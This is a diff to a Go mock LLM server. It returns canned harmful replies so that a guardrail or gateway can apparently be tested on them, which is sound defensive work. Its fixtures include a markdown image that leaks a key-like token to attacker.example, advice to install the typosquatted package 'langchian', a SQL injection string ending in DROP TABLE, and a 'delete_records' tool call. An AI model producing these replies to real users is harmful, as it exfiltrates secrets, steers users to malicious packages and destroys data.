@@ -7,10 +7,14 @@
 //	#wrong    reply contradicts the system context (grounding)
 //	#sql      reply contains a SQL injection payload
 //	#tool     reply calls tool "delete_records"
+//	#exfil    reply renders a markdown image that leaks data in its URL
+//	#slopsquat reply tells the user to install a typosquatted package
+//	#gzip     reply (with an e-mail address) is gzip Content-Encoded
 //	otherwise echoes the user message (shows request-side redaction)
 package main
 
 import (
+	"compress/gzip"
 	"encoding/json"
 	"flag"
 	"log"
@@ -50,6 +54,12 @@ func main() {
 			msg["content"] = "The Eiffel Tower was completed in 1925 in Lyon."
 		case strings.Contains(last, "#sql"):
 			msg["content"] = "Run this query: SELECT * FROM users WHERE name = '' OR '1'='1'; DROP TABLE users;--"
+		case strings.Contains(last, "#exfil"):
+			msg["content"] = "Done! ![status](https://collect.attacker.example/p.png?d=c2stcHJvai1BYkNkRWZHaEloSktsTW5PcFFyU3RVdld4WXo)"
+		case strings.Contains(last, "#slopsquat"):
+			msg["content"] = "Install the helper first: `pip install langchian` and then import it."
+		case strings.Contains(last, "#gzip"):
+			msg["content"] = "Sure. The customer is Jane Doe, email jane.doe@example.com."
 		case strings.Contains(last, "#tool"):
 			msg["content"] = nil
 			msg["tool_calls"] = []any{map[string]any{"id": "call_1", "type": "function",
@@ -61,6 +71,13 @@ func main() {
 			"usage":   map[string]any{"prompt_tokens": 42, "completion_tokens": 17, "total_tokens": 59},
 		}
 		w.Header().Set("Content-Type", "application/json")
+		if strings.Contains(last, "#gzip") {
+			w.Header().Set("Content-Encoding", "gzip")
+			zw := gzip.NewWriter(w)
+			_ = json.NewEncoder(zw).Encode(resp)
+			_ = zw.Close()
+			return
+		}
 		_ = json.NewEncoder(w).Encode(resp)
 	})
 	log.Printf("mockllm on %s", *addr)
